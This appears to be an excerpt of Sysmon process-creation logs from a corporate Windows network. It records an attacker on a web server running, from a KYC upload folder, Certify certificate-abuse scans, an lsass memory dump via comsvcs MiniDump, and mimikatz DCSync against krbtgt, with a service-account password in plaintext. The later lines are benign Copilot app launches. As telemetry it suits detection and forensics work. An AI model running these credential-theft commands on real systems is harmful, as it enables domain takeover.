+2026-12-06T20:30:33.587Z | web01.corp.mizanchain.com | Certify.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493621 | id=AaJNDdS-1sivR2skSzTC
+   CMD: Certify.exe  
+2026-12-06T20:30:33.551Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493623 | id=AaJNDdS-1sivR2skSzTA
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & Certify.exe 2>&1
+2026-12-06T20:30:31.426Z | web01.corp.mizanchain.com | Certify.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493639 | id=AaJNDdS-1sivR2skSzRx
+   CMD: Certify.exe  find /vulnerable /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:corp.mizanchain.com\svc_settle /password:o3WJkSxBUQ1O6GA1G2HRBO7SAa1! /ca:ca01.corp.mizanchain.com 
+2026-12-06T20:30:31.390Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493641 | id=AaJNDdS-1sivR2skSzRv
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & Certify.exe find /vulnerable /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:corp.mizanchain.com\svc_settle /password:o3WJkSxBUQ1O6GA1G2HRBO7SAa1! /ca:ca01.corp.mizanchain.com 2>&1
+2026-12-06T20:30:28.033Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493654 | id=AaJNDdS-1sivR2skSTTE
+   CMD: "cmd.exe" /c whoami & cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & dir Rubeus.exe 2>&1
+2026-12-06T19:50:51.259Z | web01.corp.mizanchain.com | mk.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:496779 | id=AaJM6NS-1sivR2DQS1fW
+   CMD: mk.exe  "lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:krbtgt /authuser:svc_settle /authdomain:MIZAN /authpassword:o3WJkSxBUQ1O6GA1G2HRBO7SAa1!"  
+2026-12-06T19:50:51.219Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:496781 | id=AaJM6NS-1sivR2DQS1fU
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & mk.exe "lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:krbtgt /authuser:svc_settle /authdomain:MIZAN /authpassword:o3WJkSxBUQ1O6GA1G2HRBO7SAa1!" > dc2.txt 2>&1 & ping -n 8 127.0.0.1 >nul & type dc2.txt
+2026-12-06T19:50:41.119Z | web01.corp.mizanchain.com | findstr.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:496822 | id=AaJM6NS-1sivR2CpQBHj
+   CMD: findstr  /i mimi
+2026-12-06T19:50:41.076Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:496827 | id=AaJM6NS-1sivR2CpQBHb
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & dir dc1.txt & type dc1.txt & tasklist | findstr /i mimi
+2026-12-06T19:48:38.272Z | web01.corp.mizanchain.com | mk.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:496939 | id=AaJM5tS-1sivR1_EyBH9
+   CMD: mk.exe  "lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:krbtgt"  
+2026-12-06T19:48:38.234Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:496941 | id=AaJM5tS-1sivR1_EyBH7
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & mk.exe "lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:krbtgt" > dc1.txt 2>&1 & ping -n 8 127.0.0.1 >nul & type dc1.txt
+2026-12-06T19:47:05.099Z | web01.corp.mizanchain.com | mk.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:497179 | id=AaJM5dS-1sivR19zcJfR
+   CMD: mk.exe  "lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:krbtgt /authuser:svc_settle /authdomain:MIZAN /authpassword:o3WJkSxBUQ1O6GA1G2HRBO7SAa1!" 
+2026-12-06T19:47:05.050Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:497181 | id=AaJM5dS-1sivR19zcJfP
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & mk.exe "lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:krbtgt /authuser:svc_settle /authdomain:MIZAN /authpassword:o3WJkSxBUQ1O6GA1G2HRBO7SAa1!" 2>&1
+2026-12-06T19:46:57.072Z | web01.corp.mizanchain.com | ps.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:497199 | id=AaJM5dS-1sivR19MZGvk
+   CMD: C:\Windows\Temp\ps.exe  -c "cmd /c echo TRY3 > C:\Windows\Temp\o3.txt" 
+2026-12-06T19:46:57.024Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:497201 | id=AaJM5dS-1sivR19MZGvi
+   CMD: "cmd.exe" /c C:\Windows\Temp\ps.exe -c "cmd /c echo TRY3 > C:\Windows\Temp\o3.txt" 2>&1
+2026-12-06T19:46:49.844Z | web01.corp.mizanchain.com | ps.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:497227 | id=AaJM5dS-1sivR18lVF8w
+   CMD: C:\Windows\Temp\ps.exe  -c "cmd /c echo TRY2 > C:\Windows\Temp\o3.txt" 
+2026-12-06T19:46:49.796Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:497229 | id=AaJM5dS-1sivR18lVF8u
+   CMD: "cmd.exe" /c C:\Windows\Temp\ps.exe -c "cmd /c echo TRY2 > C:\Windows\Temp\o3.txt" 2>&1
+2026-12-06T19:46:42.614Z | web01.corp.mizanchain.com | ps.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:497244 | id=AaJM5NS-1sivR1_-QCWq
+   CMD: C:\Windows\Temp\ps.exe  -c "cmd /c echo TRY1 > C:\Windows\Temp\o3.txt" 
+2026-12-06T19:46:42.567Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:497246 | id=AaJM5NS-1sivR1_-QCWo
+   CMD: "cmd.exe" /c C:\Windows\Temp\ps.exe -c "cmd /c echo TRY1 > C:\Windows\Temp\o3.txt" 2>&1
+2026-12-06T19:46:14.296Z | web01.corp.mizanchain.com | ps.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:497355 | id=AaJM5NS-1sivR1-vB7MH
+   CMD: C:\Windows\Temp\ps.exe  -c "cmd /c whoami > C:\Windows\Temp\o2.txt 2>&1" 
+2026-12-06T19:46:14.250Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:497357 | id=AaJM5NS-1sivR1-vB7MF
+   CMD: "cmd.exe" /c C:\Windows\Temp\ps.exe -c "cmd /c whoami > C:\Windows\Temp\o2.txt 2>&1" 2>&1
+2026-12-06T19:46:12.224Z | web01.corp.mizanchain.com | ps.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:497366 | id=AaJM5NS-1sivR16I7Fcw
+   CMD: C:\Windows\Temp\ps.exe  -h 
+2026-12-06T19:46:12.178Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:497368 | id=AaJM5NS-1sivR16I7Fcu
+   CMD: "cmd.exe" /c C:\Windows\Temp\ps.exe -h 2>&1
+2026-12-06T19:45:45.327Z | web01.corp.mizanchain.com | ps.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:497427 | id=AaJM5NS-1sivR1460T3c
+   CMD: C:\Windows\Temp\ps.exe  -h 
+2026-12-06T19:45:45.281Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:497429 | id=AaJM5NS-1sivR1460T3a
+   CMD: "cmd.exe" /c C:\Windows\Temp\ps.exe -h 2>&1
+2026-12-06T19:45:42.688Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:497435 | id=AaJM5NS-1sivR14Sw-aI
+   CMD: "cmd.exe" /c dir C:\Windows\Temp\ps.exe 2>&1
+2026-12-06T19:42:17.227Z | web01.corp.mizanchain.com | ps.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:498083 | id=AaJM4dS-1sivR10S8dC2
+   CMD: ps.exe  -d -c "cmd /c whoami"  
+2026-12-06T19:42:17.187Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:498085 | id=AaJM4dS-1sivR10S8dC0
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & ps.exe -d -c "cmd /c whoami" > psdbg.txt 2>&1 & type psdbg.txt & echo ==VER & ver
+2026-12-06T19:41:57.380Z | web01.corp.mizanchain.com | mk.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:498138 | id=AaJM4NS-1sivR13B2xo7
+   CMD: mk.exe  "exit"  
+2026-12-06T19:41:57.368Z | web01.corp.mizanchain.com | ps.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:498141 | id=AaJM4NS-1sivR13B2xo4
+   CMD: ps.exe   
+2026-12-06T19:41:57.321Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:498143 | id=AaJM4NS-1sivR13B2xo2
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & echo ==PSPLAIN & ps.exe 2>&1 & echo RC=%%ERRORLEVEL%% & echo ==MIMI & mk.exe "exit" 2>&1 & echo RC2=%%ERRORLEVEL%%
+2026-12-06T19:41:48.951Z | web01.corp.mizanchain.com | ps.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:498153 | id=AaJM4NS-1sivR12Z0DML
+   CMD: ps.exe  -c "cmd /c whoami > out.txt 2>&1 & echo DONE >> out.txt" 
+2026-12-06T19:41:48.900Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:498156 | id=AaJM4NS-1sivR12Z0DMI
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & sc query spooler & ps.exe -c "cmd /c whoami > out.txt 2>&1 & echo DONE >> out.txt" & ping -n 6 127.0.0.1 >nul & type out.txt 2>&1
+2026-12-06T19:41:45.620Z | web01.corp.mizanchain.com | ps.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:498166 | id=AaJM4NS-1sivR11ywzrp
+   CMD: ps.exe  -d -c "cmd /c whoami" 
+2026-12-06T19:41:45.520Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:498169 | id=AaJM4NS-1sivR11ywzrm
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & ps.exe -d -c "cmd /c whoami" & echo RC=%%ERRORLEVEL%%
+2026-12-06T19:41:42.720Z | web01.corp.mizanchain.com | ps.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:498181 | id=AaJM4NS-1sivR11ywzqY
+   CMD: ps.exe  -c "cmd /c whoami & hostname & cd" 
+2026-12-06T19:41:42.662Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:498187 | id=AaJM4NS-1sivR11ywzqS
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & copy /y ps.jpg ps.exe >nul & copy /y mk.jpg mk.exe >nul & dir ps.exe mk.exe & echo ==RUN & ps.exe -c "cmd /c whoami & hostname & cd" 2>&1
+2026-12-06T19:41:09.852Z | web01.corp.mizanchain.com | rundll32.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:498257 | id=AaJM39S-1sivR134nm8e
+   CMD: rundll32  comsvcs.dll, MiniDump 960 C:\Temp\l.dmp full 
+2026-12-06T19:41:09.817Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:498259 | id=AaJM39S-1sivR134nm8c
+   CMD: "cmd.exe" /c rundll32 comsvcs.dll, MiniDump 960 C:\Temp\l.dmp full & ping -n 10 127.0.0.1 >nul & dir C:\Temp\l.dmp & echo ==TASKS & tasklist /fi "imagename eq rundll32.exe"
+2026-12-06T19:41:06.521Z | web01.corp.mizanchain.com | rundll32.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:498264 | id=AaJM39S-1sivR134nm8N
+   CMD: rundll32  comsvcs.dll, MiniDump 628 C:\Temp\l.dmp full  
+2026-12-06T19:41:06.365Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:498273 | id=AaJM39S-1sivR134nm8D
+   CMD: "cmd.exe" /c echo ==SETTLE_WEB01 & net use \\web01\C$ /user:MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! 2>&1 & dir \\web01\C$\Temp 2>&1 & echo ==PID & tasklist /fi "imagename eq lsass.exe" & echo ==DUMP & rundll32 comsvcs.dll, MiniDump 628 C:\Temp\l.dmp full 2>&1 & sleep 8 & dir C:\Temp\l.dmp
+2026-12-06T19:40:56.540Z | web01.corp.mizanchain.com | findstr.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:498288 | id=AaJM39S-1sivR13Rk1Uf
+   CMD: findstr  /i "mimi rubeus"
+2026-12-06T19:40:56.458Z | web01.corp.mizanchain.com | where.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:498293 | id=AaJM39S-1sivR13Rk1Ub
+   CMD: where  mimikatz.exe  
+2026-12-06T19:40:56.308Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:498302 | id=AaJM39S-1sivR13Rk1UV
+   CMD: "cmd.exe" /c whoami /groups & echo ==ADM & net localgroup Administrators & echo ==TOOLS & dir C:\Temp & dir C:\Tools 2>&1 & where mimikatz.exe 2>&1 & dir C:\ProgramData | findstr /i "mimi rubeus"
+2026-12-06T19:39:54.595Z | web01.corp.mizanchain.com | powershell.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:498488 | id=AaJM3tS-1sivR13nSkbd
+   CMD: "powershell.exe" -NonInteractive -ExecutionPolicy Bypass -Command "$p=ConvertTo-SecureString 'o3WJkSxBUQ1O6GA1G2HRBO7SAa1!' -AsPlainText -Force; $c=New-Object System.Management.Automation.PSCredential('MIZAN\svc_settle',$p); Write-Output '=== WSMan dc01'; Test-WSMan -ComputerName dc01 -Credential $c -ErrorAction SilentlyContinue; Write-Output '=== IC dc01'; try{ Invoke-Command -ComputerName dc01 -Credential $c -ScriptBlock { hostname; whoami } -ErrorAction Stop }catch{ Write-Output ('ERR: '+$_.E
+2026-12-06T19:39:48.843Z | web01.corp.mizanchain.com | powershell.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:498523 | id=AaJM3tS-1sivR12-PNdF
+   CMD: "powershell.exe" -NonInteractive -ExecutionPolicy Bypass -Command "$p=ConvertTo-SecureString "o3WJkSxBUQ1O6GA1G2HRBO7SAa1!" -AsPlainText -Force; $c=New-Object System.Management.Automation.PSCredential("MIZAN\svc_settle",$p); "=== WSMan dc01"; Test-WSMan -ComputerName dc01 -Credential $c -ErrorAction SilentlyContinue; "=== IC dc01"; try{ Invoke-Command -ComputerName dc01 -Credential $c -ScriptBlock { hostname; whoami } -ErrorAction Stop }catch{ "ERR: "+$_.Exception.Message }; "=== IC fs01"; try{ 
+2026-12-06T21:01:03.312Z | ws01.corp.mizanchain.com | curl.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:571107 | id=AaJNKdS-1sivR4gfkI6I
+   CMD: "C:\Windows\system32\curl.exe" -s -o C:\artx\pp.jpg http://10.10.1.20/uploads/kyc/CUS-777777/pp.jpg
+2026-12-06T19:48:14.344Z | ws01.corp.mizanchain.com | copilotapp.exe | user=r.cruz | file=logs-windows.sysmon_operational-mizan.ndjson:573411 | id=AaJM5tS-1sivR19krEG4
+   CMD: "C:\Program Files (x86)\Microsoft\Copilot\Application\copilotapp.exe" --type=renderer --disable-gpu-compositing --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=15 --ssd-no-pressure-read-main-dll --launch-time-ticks=5901016928 --metrics-shmem-handle=3748,i,11541772774496488607,2022391208019431516,1048576 --field-trial-handle=2484,i,4984858489755309533,12169419565440045686,262144 --variations-seed-version --pseudonymization-sal
+2026-12-06T19:43:36.406Z | ws01.corp.mizanchain.com | copilotapp.exe | user=r.cruz | file=logs-windows.sysmon_operational-mizan.ndjson:573541 | id=AaJM4tS-1sivR15ATKm6
+   CMD: "C:\Program Files (x86)\Microsoft\Copilot\Application\copilotapp.exe" --type=gpu-process --disable-gpu-sandbox --gpu-vendor-id=5140 --gpu-device-id=140 --gpu-sub-system-id=0 --gpu-revision=0 --gpu-driver-version=10.0.26100.9818 --gpu-preferences=WAAAAAAAAABoAACBAAAAAAAAAAAAAGAAQAAAAAAAAAAAAAAAAAAAADgAAAAAAAAAAAAAAAAAAAAQAAAAAAAAAAAAAAAAAAAAKAAAAAAAAAAoAAAAAAAAAAgAAAAAAAAADAAAAAEAAAAAAAAAAAAAAAgAAAAAAAAACAAAAAAAAAA= --use-gl=angle --use-angle=d3d11-warp-webgl --skip-read-main-dll --metrics-shmem-
+2026-12-06T19:43:14.297Z | ws01.corp.mizanchain.com | copilotapp.exe | user=r.cruz | file=logs-windows.sysmon_operational-mizan.ndjson:573553 | id=AaJM4dS-1sivR17yN4RU
+   CMD: "C:\Program Files (x86)\Microsoft\Copilot\Application\copilotapp.exe" --type=renderer --disable-gpu-compositing --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=13 --ssd-no-pressure-read-main-dll --launch-time-ticks=5600967278 --metrics-shmem-handle=6652,i,5891325318329246020,416099199241598776,1048576 --field-trial-handle=2484,i,4984858489755309533,12169419565440045686,262144 --variations-seed-version --pseudonymization-salt-
+2026-12-06T19:42:14.264Z | ws01.corp.mizanchain.com | copilotapp.exe | user=r.cruz | file=logs-windows.sysmon_operational-mizan.ndjson:573569 | id=AaJM4dS-1sivR10H8dxm
+   CMD: "C:\Program Files (x86)\Microsoft\Copilot\Application\copilotapp.exe" --type=renderer --disable-gpu-compositing --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=12 --ssd-no-pressure-read-main-dll --launch-time-ticks=5540932776 --metrics-shmem-handle=6704,i,3170872827152506007,11291587011549010745,1048576 --field-trial-handle=2484,i,4984858489755309533,12169419565440045686,262144 --variations-seed-version --pseudonymization-sal
+2026-12-06T19:41:44.224Z | ws01.corp.mizanchain.com | copilotapp.exe | user=r.cruz | file=logs-windows.sysmon_operational-mizan.ndjson:573601 | id=AaJM4NS-1sivR12Oz6c2
+   CMD: "C:\Program Files (x86)\Microsoft\Copilot\Application\copilotapp.exe" --type=renderer --disable-gpu-compositing --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=11 --skip-read-main-dll --launch-time-ticks=5510894368 --metrics-shmem-handle=3528,i,8574321911399820164,16515676747254971656,1048576 --field-trial-handle=2484,i,4984858489755309533,12169419565440045686,262144 --variations-seed-version --pseudonymization-salt-handle=25
+2026-12-06T19:41:40.011Z | ws01.corp.mizanchain.com | copilotapp.exe | user=r.cruz | file=logs-windows.sysmon_operational-mizan.ndjson:573621 | id=AaJM4NS-1sivR11nwQHa
+   CMD: "C:\Program Files (x86)\Microsoft\Copilot\Application\copilotapp.exe" --undocked-host-pipe-name=1.b57fc053996b46f28dc587d2b24dadce --undocked-host-kind=browser-owned --undocked-bridge-correlation-id=6f8320e4341fe4cc --undocked-bridge-framing=v1 --no-startup-window
+2026-12-06T19:41:39.199Z | ws01.corp.mizanchain.com | copilotapp.exe | user=r.cruz | file=logs-windows.sysmon_operational-mizan.ndjson:573646 | id=AaJM4NS-1sivR11nwQHD
+   CMD: "C:\Program Files (x86)\Microsoft\Copilot\Application\copilotapp.exe" --type=renderer --disable-gpu-compositing --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=10 --skip-read-main-dll --launch-time-ticks=5505868696 --metrics-shmem-handle=6704,i,11063045136067613757,5095974212648897301,1048576 --field-trial-handle=2484,i,4984858489755309533,12169419565440045686,262144 --variations-seed-version --pseudonymization-salt-handle=25
+2026-12-06T19:41:38.068Z | ws01.corp.mizanchain.com | copilotapp.exe | user=r.cruz | file=logs-windows.sysmon_operational-mizan.ndjson:573706 | id=AaJM4NS-1sivR11nwQFt
+   CMD: "C:\Program Files (x86)\Microsoft\Copilot\Application\copilotapp.exe" --type=renderer --disable-gpu-compositing --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=8 --skip-read-main-dll --launch-time-ticks=5504738525 --metrics-shmem-handle=5676,i,13894755097813122500,10329132277725694761,1048576 --field-trial-handle=2484,i,4984858489755309533,12169419565440045686,262144 --variations-seed-version --pseudonymization-salt-handle=25
+2026-12-06T19:41:38.029Z | ws01.corp.mizanchain.com | copilotapp.exe | user=r.cruz | file=logs-windows.sysmon_operational-mizan.ndjson:573709 | id=AaJM4NS-1sivR11nwQFq
+   CMD: "C:\Program Files (x86)\Microsoft\Copilot\Application\copilotapp.exe" --type=renderer --disable-gpu-compositing --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=7 --skip-read-main-dll --launch-time-ticks=5504694281 --metrics-shmem-handle=5500,i,4266844990824179787,9575923775584065236,1048576 --field-trial-handle=2484,i,4984858489755309533,12169419565440045686,262144 --variations-seed-version --pseudonymization-salt-handle=2508
+2026-12-06T19:41:36.558Z | ws01.corp.mizanchain.com | copilotapp.exe | user=r.cruz | file=logs-windows.sysmon_operational-mizan.ndjson:573778 | id=AaJM4NS-1sivR11nwAGt
+   CMD: "C:\Program Files (x86)\Microsoft\Copilot\Application\copilotapp.exe" --type=renderer --top-chrome-webui --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=6 --skip-read-main-dll --launch-time-ticks=5503215416 --metrics-shmem-handle=3524,i,17379481130411347877,15202138545418636493,1048576 --field-trial-handle=2484,i,4984858489755309533,12169419565440045686,262144 --variations-seed-version --pseudonymization-salt-handle=2508,i,11
+2026-12-06T19:41:36.552Z | ws01.corp.mizanchain.com | copilotapp.exe | user=r.cruz | file=logs-windows.sysmon_operational-mizan.ndjson:573779 | id=AaJM4NS-1sivR11nwAGs
+   CMD: "C:\Program Files (x86)\Microsoft\Copilot\Application\copilotapp.exe" --type=renderer --ntp-process --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=5 --ssd-no-pressure-read-main-dll --launch-time-ticks=5503204307 --metrics-shmem-handle=3500,i,10730401450338814179,8023566452712417243,1048576 --field-trial-handle=2484,i,4984858489755309533,12169419565440045686,262144 --variations-seed-version --pseudonymization-salt-handle=2508
+2026-12-06T19:41:36.506Z | ws01.corp.mizanchain.com | copilotapp.exe | user=r.cruz | file=logs-windows.sysmon_operational-mizan.ndjson:573791 | id=AaJM4NS-1sivR11nwAGh
+   CMD: "C:\Program Files (x86)\Microsoft\Copilot\Application\copilotapp.exe" --type=utility --utility-sub-type=storage.mojom.StorageService --lang=en-US --service-sandbox-type=service --startup-read-main-dll --metrics-shmem-handle=2988,i,16723025202080134823,6242833226469254535,524288 --field-trial-handle=2484,i,4984858489755309533,12169419565440045686,262144 --variations-seed-version --pseudonymization-salt-handle=2508,i,11761430286049164838,4402899478600632252,4 --trace-process-track-uuid=31907089900
+2026-12-06T19:41:36.440Z | ws01.corp.mizanchain.com | copilotapp.exe | user=r.cruz | file=logs-windows.sysmon_operational-mizan.ndjson:573799 | id=AaJM4NS-1sivR11nwAGY
+   CMD: "C:\Program Files (x86)\Microsoft\Copilot\Application\copilotapp.exe" --type=utility --utility-sub-type=network.mojom.NetworkService --lang=en-US --service-sandbox-type=none --startup-read-main-dll --metrics-shmem-handle=2852,i,4102640749826885340,11496484863072546811,524288 --field-trial-handle=2484,i,4984858489755309533,12169419565440045686,262144 --variations-seed-version --pseudonymization-salt-handle=2508,i,11761430286049164838,4402899478600632252,4 --trace-process-track-uuid=31907089891229
+2026-12-06T19:41:36.422Z | ws01.corp.mizanchain.com | copilotapp.exe | user=r.cruz | file=logs-windows.sysmon_operational-mizan.ndjson:573802 | id=AaJM4NS-1sivR11nwAGV
+   CMD: "C:\Program Files (x86)\Microsoft\Copilot\Application\copilotapp.exe" --type=gpu-process --gpu-recent-crash-count=0 --gpu-preferences=WAAAAAAAAABgAACBAAAAAAAAAAAAAGAAQAAAAAAAAAADAAAAAAAAADgAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAKAAAAAAAAAAoAAAAAAAAAAgAAAAAAAAAEAAAAAIAAAABAAAAAAAAAAgAAAAAAAAACAAAAAAAAAA= --startup-read-main-dll --metrics-shmem-handle=2032,i,18279740669052801078,11316244561506561897,262144 --field-trial-handle=2484,i,4984858489755309533,12169419565440045686,262144 --variations-s
+2026-12-06T19:41:36.258Z | ws01.corp.mizanchain.com | copilotapp.exe | user=r.cruz | file=logs-windows.sysmon_operational-mizan.ndjson:573814 | id=AaJM4NS-1sivR11nwAGK
+   CMD: "C:\Program Files (x86)\Microsoft\Copilot\Application\copilotapp.exe" --type=crashpad-handler "--user-data-dir=C:\Users\r.cruz\AppData\Local\Microsoft\Copilot\User Data" /prefetch:4 --monitor-self-annotation=ptype=crashpad-handler --user-stream-region=604,65568 "--database=C:\Users\r.cruz\AppData\Local\Microsoft\Copilot\User Data\Crashpad" --annotation=IsOfficialBuild=1 --annotation=channel= --annotation=chromium-version=158.0.8127.108 "--annotation=exe=C:\Program Files (x86)\Microsoft\Copilot\A
+2026-12-06T19:41:36.157Z | ws01.corp.mizanchain.com | copilotapp.exe | user=r.cruz | file=logs-windows.sysmon_operational-mizan.ndjson:573818 | id=AaJM4NS-1sivR11nwAGF
+   CMD: "C:\Program Files (x86)\Microsoft\Copilot\Application\copilotapp.exe" --no-startup-window --copilot-logical-boot-id=caa74ccd-2802-46e3-8db3-a985a5c4c06a /prefetch:5
+2026-12-06T18:18:12.855Z | ws01.corp.mizanchain.com | copilotapp.exe | user=r.cruz | file=logs-windows.sysmon_operational-mizan.ndjson:578140 | id=AaJMlNS-1sivR0oUHC3H
+   CMD: "C:\Program Files (x86)\Microsoft\Copilot\Application\copilotapp.exe" --type=renderer --disable-gpu-compositing --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=15 --ssd-no-pressure-read-main-dll --launch-time-ticks=499477334 --metrics-shmem-handle=1732,i,10943322671810307869,18035417000648451772,1048576 --field-trial-handle=2548,i,550639935922614686,9683558972159936198,262144 --variations-seed-version --pseudonymization-salt-
+2026-12-06T18:13:34.371Z | ws01.corp.mizanchain.com | copilotapp.exe | user=r.cruz | file=logs-windows.sysmon_operational-mizan.ndjson:578408 | id=AaJMj9S-1sivR0nYe1G1
+   CMD: "C:\Program Files (x86)\Microsoft\Copilot\Application\copilotapp.exe" --type=gpu-process --disable-gpu-sandbox --gpu-vendor-id=5140 --gpu-device-id=140 --gpu-sub-system-id=0 --gpu-revision=0 --gpu-driver-version=10.0.26100.9818 --gpu-preferences=WAAAAAAAAABoAACBAAAAAAAAAAAAAGAAQAAAAAAAAAAAAAAAAAAAADgAAAAAAAAAAAAAAAAAAAAQAAAAAAAAAAAAAAAAAAAAKAAAAAAAAAAoAAAAAAAAAAgAAAAAAAAADAAAAAEAAAAAAAAAAAAAAAgAAAAAAAAACAAAAAAAAAA= --use-gl=angle --use-angle=d3d11-warp-webgl --skip-read-main-dll --metrics-shmem-
+2026-12-06T18:13:12.820Z | ws01.corp.mizanchain.com | copilotapp.exe | user=r.cruz | file=logs-windows.sysmon_operational-mizan.ndjson:578499 | id=AaJMj9S-1sivR0mKcApS
